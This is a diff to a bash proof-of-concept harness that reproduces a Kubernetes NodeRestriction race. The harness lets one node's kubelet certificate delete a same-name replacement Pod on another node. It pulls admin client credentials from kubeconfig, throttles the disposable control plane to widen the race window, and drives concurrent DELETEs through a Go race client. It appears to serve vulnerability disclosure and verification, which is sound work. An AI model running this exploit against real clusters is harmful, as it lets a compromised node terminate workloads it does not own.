@@ -14,8 +14,10 @@ NODE_CERT="$WORK_DIR/node-client.crt"
 NODE_KEY="$WORK_DIR/node-client.key"
 NODE_KUBECONFIG="$WORK_DIR/node.kubeconfig"
 CA_FILE="$WORK_DIR/ca.crt"
+ADMIN_CERT="$WORK_DIR/admin-client.crt"
+ADMIN_KEY="$WORK_DIR/admin-client.key"
 RESULTS_FILE="$WORK_DIR/delete-results.csv"
-OLD_DELETED_MARKER="$WORK_DIR/old-deleted"
+NEW_POD_UID_FILE="$WORK_DIR/new-pod-uid"
 RACE_LOG="$WORK_DIR/race.log"
 
 cleanup() {
@@ -82,6 +84,11 @@ fi
 SERVER="$(kubectl config view --minify -o jsonpath='{.clusters[0].cluster.server}')"
 CA_DATA="$(kubectl config view --raw --minify -o jsonpath='{.clusters[0].cluster.certificate-authority-data}')"
 printf '%s' "$CA_DATA" | base64 -d > "$CA_FILE"
+ADMIN_CERT_DATA="$(kubectl config view --raw --minify -o jsonpath='{.users[0].user.client-certificate-data}')"
+ADMIN_KEY_DATA="$(kubectl config view --raw --minify -o jsonpath='{.users[0].user.client-key-data}')"
+printf '%s' "$ADMIN_CERT_DATA" | base64 -d > "$ADMIN_CERT"
+printf '%s' "$ADMIN_KEY_DATA" | base64 -d > "$ADMIN_KEY"
+chmod 600 "$ADMIN_CERT" "$ADMIN_KEY"
 cat > "$NODE_KUBECONFIG" <<EOF
 apiVersion: v1
 kind: Config
@@ -105,6 +112,9 @@ EOF
 chmod 600 "$NODE_KUBECONFIG"
 
 kubectl create namespace "$NAMESPACE"
+# Slow the disposable control plane slightly to widen the informer/storage
+# scheduling window without changing the NodeRestriction implementation.
+docker update --cpus=0.75 "$CLUSTER_NAME-control-plane" >/dev/null
 (
   cd "$WORK_DIR"
   GO111MODULE=off go build -o race-delete "$GITHUB_WORKSPACE/security-research/k8s-noderestriction-stale-pod-delete/poc/race-delete.go"
@@ -120,7 +130,7 @@ run_attempt() {
   local new_json="$WORK_DIR/new-$index.json"
   local old_json="$WORK_DIR/old-$index.json"
   local old_uid new_uid
-  rm -f "$OLD_DELETED_MARKER" "$RESULTS_FILE" "$RACE_LOG"
+  rm -f "$NEW_POD_UID_FILE" "$RESULTS_FILE" "$RACE_LOG"
 
   cat > "$old_yaml" <<EOF
 apiVersion: v1
@@ -160,52 +170,32 @@ EOF
   # Control: Node A can GET the old Pod because it is genuinely assigned to A.
   kubectl --kubeconfig="$NODE_KUBECONFIG" -n "$NAMESPACE" get pod "$pod_name" -o json >/dev/null
 
+  # Prepare a valid replacement Pod object locally. The Go race driver
+  # creates it over the admin TLS connection immediately after it observes
+  # the old UID's successful DELETE response.
+  kubectl create --dry-run=client -f "$new_yaml" -o json > "$new_json"
+
   echo "[INFO] Attempt $index: old Pod $pod_name UID=$old_uid on $NODE_A"
   echo "[INFO] Start concurrent DELETEs using Node A's real kubelet certificate"
-  RESULTS_FILE="$RESULTS_FILE" OLD_DELETED_MARKER="$OLD_DELETED_MARKER" \
-    "$WORK_DIR/race-delete" "$SERVER" "$CA_FILE" "$NODE_CERT" "$NODE_KEY" "$NAMESPACE" "$pod_name" "$old_uid" 5 64 > "$RACE_LOG" 2>&1 &
+  RESULTS_FILE="$RESULTS_FILE" NEW_POD_UID_FILE="$NEW_POD_UID_FILE" \
+    "$WORK_DIR/race-delete" "$SERVER" "$CA_FILE" "$NODE_CERT" "$NODE_KEY" \
+    "$ADMIN_CERT" "$ADMIN_KEY" "$NAMESPACE" "$pod_name" "$old_uid" 10 128 "$new_json" > "$RACE_LOG" 2>&1 &
   local race_pid=$!
 
-  # Wait only for Node A to delete the old Pod. The same-name replacement is
-  # created immediately while NodeRestriction's Pod informer may still hold
-  # the old Node-A object. The attacker keeps issuing DELETE requests.
-  local old_deleted=0
-  for _ in $(seq 1 400); do
-    if [[ -f "$OLD_DELETED_MARKER" ]]; then
-      old_deleted=1
-      break
-    fi
-    sleep 0.005
-  done
-  if [[ "$old_deleted" -ne 1 ]]; then
-    echo "[INFO] Race client did not delete the old Pod during this attempt"
-    wait "$race_pid" || true
-    cat "$RACE_LOG"
+  local race_rc=0
+  wait "$race_pid" || race_rc=$?
+  cat "$RACE_LOG"
+  if [[ ! -s "$NEW_POD_UID_FILE" ]]; then
+    echo "[INFO] The race driver did not create the replacement Pod"
     return 1
   fi
-
-  # Create the new Pod with the same namespace/name but on the other worker.
-  # Retry only while the old Pod deletion has not become visible in storage.
-  local created=0
-  for _ in $(seq 1 100); do
-    if kubectl create -f "$new_yaml" -o json > "$new_json" 2>"$WORK_DIR/create.err"; then
-      created=1
-      break
-    fi
-    sleep 0.005
-  done
-  if [[ "$created" -ne 1 ]]; then
-    echo "[FAIL] Could not create replacement Pod on Node B"
-    cat "$WORK_DIR/create.err"
-    kill "$race_pid" 2>/dev/null || true
-    wait "$race_pid" || true
-    return 1
-  fi
-  new_uid="$(jq -er '.metadata.uid' "$new_json")"
+  new_uid="$(cat "$NEW_POD_UID_FILE")"
   echo "[INFO] Replacement Pod $pod_name UID=$new_uid on $NODE_B"
 
-  wait "$race_pid" || true
-  cat "$RACE_LOG"
+  if [[ -f "$RESULTS_FILE" ]] && awk -F, -v uid="$new_uid" '$3 == uid && $4 != "" {found=1} END{exit !found}' "$RESULTS_FILE"; then
+    echo "[PROOF] Node A forced replacement Pod UID=$new_uid on Node B=$NODE_B into Terminating"
+    return 0
+  fi
   if [[ -f "$RESULTS_FILE" ]] && awk -F, -v uid="$new_uid" '$3 == uid && $4 != "" {found=1} END{exit !found}' "$RESULTS_FILE"; then
     echo "[PROOF] Node A forced replacement Pod UID=$new_uid on Node B=$NODE_B into Terminating"
     return 0
@@ -213,9 +203,10 @@ EOF
 
   # Give informers time to converge, then verify the non-racy control is denied.
   sleep 1
-  if kubectl --kubeconfig="$NODE_KUBECONFIG" -n "$NAMESPACE" delete pod "$pod_name" --grace-period=0 --wait=false >"$WORK_DIR/negative.out" 2>&1; then
+  if kubectl --kubeconfig="$NODE_KUBECONFIG" -n "$NAMESPACE" delete pod "$pod_name" --grace-period=30 --wait=false >"$WORK_DIR/negative.out" 2>&1; then
     echo "[WARN] Node A DELETE still succeeded after cache convergence; inspect response"
     cat "$WORK_DIR/negative.out"
+    kubectl -n "$NAMESPACE" delete pod "$pod_name" --grace-period=0 --wait=true >/dev/null 2>&1 || true
     return 1
   fi
   if ! grep -Eqi 'forbidden|403|can only delete pods' "$WORK_DIR/negative.out"; then
